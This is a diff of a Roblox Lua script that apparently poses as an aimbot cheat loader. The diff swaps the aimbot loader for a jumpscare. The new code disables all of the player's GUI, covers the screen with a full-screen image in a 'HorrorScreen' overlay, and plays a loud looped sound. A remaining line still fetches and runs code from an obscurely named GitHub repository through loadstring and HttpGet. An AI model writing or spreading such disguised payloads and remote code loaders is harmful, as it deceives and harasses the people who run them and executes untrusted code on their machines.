@@ -1,4 +1,47 @@
-loadstring(game:HttpGet('https://raw.githubusercontent.com/hyjlkef/NINJA-ASSASSIN-AIMBOT/refs/heads/main/xdftghyertsdtrgesgredgrdsf'))()
+local Players = game:GetService("Players")
+local StarterGui = game:GetService("StarterGui")
+local SoundService = game:GetService("SoundService")
+
+local Player = Players.LocalPlayer
+local PlayerGui = Player:WaitForChild("PlayerGui")
+
+pcall(function()
+    StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.All, false)
+end)
+
+for _, v in ipairs(PlayerGui:GetChildren()) do
+    if v:IsA("ScreenGui") then
+        v.Enabled = false
+    end
+end
+
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Name = "HorrorScreen"
+ScreenGui.IgnoreGuiInset = true
+ScreenGui.DisplayOrder = 999999
+ScreenGui.ResetOnSpawn = false
+ScreenGui.Parent = PlayerGui
+
+local Frame = Instance.new("Frame")
+Frame.Size = UDim2.fromScale(1, 1)
+Frame.BackgroundColor3 = Color3.new(0, 0, 0)
+Frame.BorderSizePixel = 0
+Frame.Parent = ScreenGui
+
+local Image = Instance.new("ImageLabel")
+Image.Size = UDim2.fromScale(1, 1)
+Image.BackgroundTransparency = 1
+Image.Image = "rbxthumb://type=Asset&id=3557977631&w=420&h=420"
+Image.ScaleType = Enum.ScaleType.Stretch
+Image.Parent = Frame
+
+local Sound = Instance.new("Sound")
+Sound.SoundId = "rbxassetid://268116333"
+Sound.Volume = 10
+Sound.Looped = true
+Sound.Parent = SoundService
+
+Sound:Play()
 -------------------------------------------------------------------------------------------------------------------------------------------
 loadstring(game:HttpGet('https://raw.githubusercontent.com/a2b4c6d8babyibigaymona/LADOIWAJIDOWADWADAW/refs/heads/main/AWFWA232F23F23D'))()
 -------------------------------------------------------------------------------------------------------------------------------------------
